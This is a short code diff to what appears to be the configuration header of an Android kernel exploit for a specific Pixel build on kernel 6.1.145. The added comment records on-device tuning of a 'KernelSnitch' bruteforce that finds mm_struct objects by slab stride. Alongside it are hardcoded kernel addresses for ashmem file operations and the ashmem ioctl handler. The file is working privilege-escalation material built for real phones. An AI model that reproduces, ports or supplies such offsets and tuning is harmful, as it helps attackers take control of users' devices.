@@ -18,6 +18,17 @@
 
 #define BUILD_VARIANT_LABEL "cheetah-CP1A.260405.005"
 
+/* Exploit tuning: use the shared defaults (MM_STRUCT_SZ 1024,
+ * KSNITCH_COLLISIONS 8).
+ *
+ * Tried and rejected: the modular build's MM_STRUCT_SZ 0x500. Measured on
+ * device, stride 1280 makes the KernelSnitch bruteforce find no mm_struct at
+ * all ("workspace probe failed", objs_per_slab=25), whereas 1024 reliably
+ * finds one. The real mm_struct objects sit on 1024 boundaries here, so
+ * sizeof(mm_struct) rounds to a 1024 stride on 6.1.145 just as it does on
+ * 6.1.162. Do not "fix" this to 0x500 again.
+ */
+
 #define ASHMEM_MISC_FOPS 0xffffffc00a16c080ULL
 #define ASHMEM_FOPS 0xffffffc00927fe88ULL
 #define ASHMEM_IOCTL 0xffffffc008c322c8ULL
